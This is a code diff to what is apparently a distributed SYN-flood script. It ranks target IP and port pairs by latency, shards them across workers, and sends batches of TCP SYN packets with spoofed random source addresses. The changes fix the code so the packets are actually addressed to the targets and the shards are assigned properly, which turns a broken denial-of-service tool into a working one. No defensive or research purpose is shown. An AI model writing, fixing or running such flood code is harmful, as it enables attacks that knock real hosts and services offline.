@@ -30,7 +30,7 @@ for line in open(EDGES):
             pass
 
 ranked = sorted(((rtt(ip, p), ip, p) for ip, p in rows), key=lambda x: x[0])[:24]
-mine = [r for i, r in enumerate(ranked) if i % SHARDS == SHARD]
+mine = [r for i, r in enumerate(ranked) if i % SHARDS == (SHARD % SHARDS)]
 if not mine:
     log(f"shard {SHARD} empty"); sys.exit(0)
 log("shard %d: %s" % (SHARD, [(r[1], r[2], round(r[0])) for r in mine]))
@@ -50,7 +50,7 @@ last = 0.0
 idx = 0
 while time.time() < end:
     tgt = mine[idx % len(mine)]; idx += 1
-    pkts = [IP(src=rnd_ip()) /
+    pkts = [IP(src=rnd_ip(), dst=tgt[0]) /
             TCP(sport=random.randint(1024, 65535), dport=tgt[1], flags="S",
                 seq=random.randint(0, 2 ** 32 - 1)) for _ in range(BATCH)]
     s0 = time.time()
